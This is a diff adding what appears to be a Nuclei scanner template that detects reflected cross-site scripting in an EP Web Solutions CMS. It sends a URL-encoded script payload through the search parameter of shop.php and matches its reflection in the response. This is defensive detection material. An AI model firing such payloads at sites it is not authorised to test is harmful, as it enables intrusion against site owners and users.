@@ -1,0 +1,22 @@
+id: ep-web-cms-xss
+info:
+  name: EP Web Solutions CMS - Cross Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - epweb
+  - unauth
+  - cms
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/shop.php?search=%22/%3E%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "/><script>alert(document.domain)</script>") && contains(body, "EPweb")
+    condition: and
